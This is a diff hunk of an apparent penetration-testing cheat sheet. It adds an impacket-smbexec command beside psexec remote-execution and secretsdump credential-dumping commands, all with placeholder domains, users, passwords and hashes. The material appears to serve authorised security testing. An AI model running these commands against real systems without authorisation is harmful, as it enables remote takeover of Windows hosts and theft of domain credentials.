@@ -27,6 +27,9 @@ impacket-psexec <DOMAIN>/<ADMIN>:'<PASSWORD>'@<IP>
 # psexec via env KRB5CCNAME
 impacket-psexec -k -no-pass <HOSTNAME>.<ETC_HOST_FQDN> -dc-ip <DC_IP>
 
+# smbexec
+impacket-smbexec "<user>:<pass>@<ip>"
+
 # secretsdump
 impacket-secretsdump <DOMAIN>/<VICTIM>@<ETC_HOST_FQDN> -hashes <LMHASH>:<NTHASH>
 impacket-secretsdump <DOMAIN>/<VICTIM>:<PASS>@<ETC_HOST_FQDN> -just-dc-user <SINGLE_USER>
